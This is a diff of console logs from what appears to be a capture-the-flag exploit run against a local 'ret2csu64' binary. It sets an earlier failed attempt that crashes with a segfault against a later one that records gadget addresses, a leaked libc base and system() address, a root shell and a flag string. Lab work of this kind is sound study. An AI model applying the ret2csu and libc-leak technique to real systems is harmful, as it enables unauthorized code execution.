@@ -1,7 +1,8 @@
+[*] csu: pop_rbx=0x4012ba call=0x4012a0 vuln=0x4011dd bss=0x404060
 [x] Starting local process '/work/challenges/ret2csu64/ret2csu64'
-[+] Starting local process '/work/challenges/ret2csu64/ret2csu64': pid 6489
-[+] read=0x7d4ac48ae1e0 libc_base=0x7d4ac47a0000 system=0x7d4ac47f2290
-What is your answer?
-What is your answer?
-sh: 1: �ɘ�J}: not found
-[*] Process '/work/challenges/ret2csu64/ret2csu64' stopped with exit code -11 (SIGSEGV) (pid 6489)
+[+] Starting local process '/work/challenges/ret2csu64/ret2csu64': pid 10
+[*] Loading gadgets for '/lib/x86_64-linux-gnu/libc.so.6'
+[+] read=0x7a11919f71e0 libc_base=0x7a11918e9000 system=0x7a119193b290
+uid=0(root) gid=0(root) groups=0(root)
+ret2csu_GOT_SHELL
+[*] Process '/work/challenges/ret2csu64/ret2csu64' stopped with exit code -11 (SIGSEGV) (pid 10)
